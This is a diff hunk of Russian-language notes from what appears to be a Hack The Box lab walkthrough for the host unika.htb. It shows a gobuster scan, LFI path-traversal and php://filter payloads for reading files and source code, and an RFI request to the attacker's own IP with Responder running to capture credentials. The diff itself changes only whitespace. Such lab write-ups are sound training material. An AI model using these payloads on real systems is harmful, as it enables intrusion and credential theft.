@@ -6,7 +6,8 @@ gobuster dir -w /usr/share/dirbuster/wordlist/directory-list-lowercase-2.3-mediu
 http://unika.htb/index.php?page=../../../../../../../../windows/system32/drivers/etc/hosts эксплуатируем LFI в параметр pages 
 http://unika.htb/index.php?page=C:/windows/system32/drivers/etc/hosts или вот так
 с https://book.hacktricks.xyz/pentesting-web/file-inclusion берем из раздела LFI RFI using php wrappers и вставляет в параметр page  
-http://unika.htb/index.php?page=php://filter/convert.base64-encode/resource=index.php получаем index.php в base 64, можем расшифровать base64 -d 
+http://unika.htb/index.php?page=php://filter/convert.base64-encode/resource=index.php получаем index.php в base 64, можем расшифровать base64 -d  
+ 
 ![image](https://user-images.githubusercontent.com/78591668/164404261-c974ae18-8192-43bf-ae6e-ddb4d9d8abe6.png)  
 затем с используем RFI //ip_вашего_интерфейса/somefile и включаем программу responder (инструмент для выполнения атак mitm)  
 responder -I tun0  
